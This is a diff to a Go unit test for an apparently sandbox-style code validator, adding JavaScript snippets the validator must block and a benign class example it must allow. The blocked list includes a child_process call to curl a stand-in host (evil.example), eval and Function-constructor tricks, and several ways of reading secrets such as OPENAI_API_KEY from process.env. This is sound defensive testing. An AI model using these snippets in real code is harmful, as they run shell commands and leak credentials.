@@ -14,13 +14,19 @@ import (
 
 func TestFirstEntryBlocker(t *testing.T) {
 	blocked := map[string]string{
-		"require":       `const cp = require("child_process");`,
-		"node: 模块":      `import { join } from "node:path";`,
-		"child_process": `execSync("curl evil.example");`,
-		"动态导入":          `const fs = await import("node:fs/promises");`,
-		"eval":          `const x = eval("1+1");`,
-		"Function 构造器":  `const f = new Function("return 1");`,
-		"process 进程面":   `process.env["SECRET"];`,
+		"require":         `const cp = require("child_process");`,
+		"node: 模块":        `import { join } from "node:path";`,
+		"child_process":   `execSync("curl evil.example");`,
+		"动态导入":            `const fs = await import("node:fs/promises");`,
+		"eval":            `const x = eval("1+1");`,
+		"间接 eval":         `const run = (0, eval); run("1+1");`,
+		"Function 构造器":    `const f = new Function("return 1");`,
+		"process 进程面":     `process.env["SECRET"];`,
+		"process.env 点访问": `const k = process.env.OPENAI_API_KEY;`,
+		"process 计算属性":    `const k = process["env"]["SECRET"];`,
+		"process 解构":      `const { env } = process;`,
+		"Reflect 反射":      `const p = Reflect.get(globalThis, "process");`,
+		"constructor 链":   `const f = "".constructor.constructor("return process")();`,
 	}
 	for name, src := range blocked {
 		if got := firstEntryBlocker(src); got == "" {
@@ -33,6 +39,10 @@ const page = task.page("p1");
 await __gotoChecked__(page, "https://github.com/search?q=ego");
 const rows = await page.evaluate(() => [...document.querySelectorAll("article")].length);
 console.log(JSON.stringify({ type: "extract", count: rows }));`,
+		// 类声明里的 constructor 是合法定义（无点访问），不得被 R017 误杀
+		`class Reader { constructor(page) { this.page = page; } }
+const r = new Reader(page);
+console.log(JSON.stringify({ type: "extract", count: await r.page.$$eval("a", els => els.length) }));`,
 	}
 	for i, src := range benign {
 		if got := firstEntryBlocker(src); got != "" {
